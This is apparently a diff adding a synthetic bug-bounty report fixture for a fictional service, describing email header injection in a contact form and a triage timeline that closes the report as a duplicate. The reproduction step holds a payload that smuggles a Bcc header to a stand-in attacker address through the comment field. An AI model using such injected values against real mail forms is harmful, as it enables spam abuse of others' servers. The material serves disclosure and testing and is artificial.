@@ -1,0 +1,32 @@
+id: BRM-309
+title: "Email header injection in the contact form"
+vulnerability_information: |
+  ## Summary
+  Email header injection in the contact form.
+
+  ## Steps to reproduce
+  ```
+  POST {{base_url}}/api/Feedbacks
+  {"comment":"hi\r\nBcc: list@attacker.example","rating":5}
+  ```
+
+  ## Observed
+  The support notification is also delivered to the injected Bcc.
+
+  ## Impact
+  Abuse of Bramble's mail server for spam.
+
+  Tested with two accounts I own. Let me know if anything is unclear.
+impact: |
+  Abuse of Bramble's mail server for spam.
+timeline:
+  - after: 2h
+    by: team
+    do: comment
+    internal: true
+    message: "Same root cause as {{report:BRM-297}}."
+  - after: 15m
+    by: team
+    do: state
+    state: duplicate
+    message: "Thanks — this was already reported in {{report:BRM-297}}, so we're closing it as a duplicate."
